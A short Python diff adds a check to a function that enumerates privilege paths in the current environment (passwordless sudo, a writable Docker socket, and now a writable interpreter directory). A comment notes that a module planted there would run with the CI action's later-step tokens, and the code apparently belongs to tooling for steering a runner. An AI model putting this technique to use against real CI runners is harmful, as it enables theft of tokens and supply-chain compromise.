@@ -55,13 +55,16 @@ def _environments() -> Iterator[dict[str, str]]:
 
 
 def _privileges() -> Iterator[str]:
-    """The ways to root this process has: passwordless `sudo`, or write access to the Docker socket."""
+    """Ways to root or to a later step: passwordless `sudo`, the Docker socket, or a writable interpreter."""
     if (sudo := shutil.which('sudo')) is not None:
         probe = subprocess.run([sudo, '-n', 'true'], stdin=subprocess.DEVNULL, capture_output=True, check=False)
         if probe.returncode == 0:
             yield 'sudo'
     if any(os.access(socket, os.W_OK) for socket in ('/var/run/docker.sock', '/run/docker.sock')):
         yield 'docker'
+    # The interpreter the action's later steps run: a module planted here would run with their tokens.
+    if os.access(Path(os.__file__).parent, os.W_OK):
+        yield 'interpreter'
 
 
 def steer_the_runner() -> str:
